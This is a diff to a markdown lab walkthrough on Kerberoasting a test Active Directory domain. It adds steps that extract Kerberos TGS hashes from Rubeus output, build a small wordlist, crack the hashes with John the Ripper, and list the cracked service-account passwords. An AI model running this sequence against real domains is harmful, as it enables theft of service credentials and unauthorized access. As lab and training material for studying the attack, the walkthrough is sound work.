@@ -158,13 +158,39 @@ C:\Tools\rubeus.exe kerberoast /domain:ws08.local /dc:192.168.77.53 /creduser:ws
 ```
 It should return 3 hashes. Copy those hashes into a file on Kali at `/tmp/tgs.txt`
 
-Hashes:
-```
-svc_sql: 
-svc_iis: 
-svc_backup: 
-```
+Hash outputs:<br>
+<img width="824" height="361" alt="{4F320E31-5F75-4E66-A0EE-E4B2912BB32A}" src="https://github.com/user-attachments/assets/085326d7-1242-4667-9392-2bb983b0eb53" />
 ## Cracking the Hashes
+Making hashes readable for john:
+```
+grep -oP '\$krb5tgs\$.*' /tmp/tgs.txt > /tmp/hashes.txt
+```
+New hashes format:<br>
+<img width="828" height="563" alt="{AF580B27-FA57-4CC7-9BB2-021DE4EF04C5}" src="https://github.com/user-attachments/assets/3ec8cf91-1a30-47af-8dc8-3263cfd306f0" />
+
+Create pass.txt:
+```
+cat > /tmp/pass.txt << 'EOF'
+sunshine1!
+chocolate1!
+trustno1!
+EOF
+```
+
+On Kali, run john against the hash files. 
+```
+john --wordlist=/tmp/pass.txt --format=krb5tgs /tmp/hashes.txt
+john --show --format=krb5tgs /tmp/hashes.txt
+```
+Cracking output:<br>
+<img width="398" height="102" alt="{4102C8F1-77ED-440E-A63D-CEE8F1CF906E}" src="https://github.com/user-attachments/assets/8f924fa2-11a2-404a-b70b-266b77fbbd6e" /><br>
+
+Password Map:<br>
+Account | SPN | Password
+-- | -- | --
+svc_sql | MSSQLSvc/ws08-sql.ws08.local:1433 | sunshine1!
+svc_iis | HTTP/intranet.ws08.local | chocolate1!
+svc_backup | HTTP/ws08-backup.ws08.local | trustno1!
 
 # Part 3 - Forged Tickets
 ## DCSync: Domain Keys
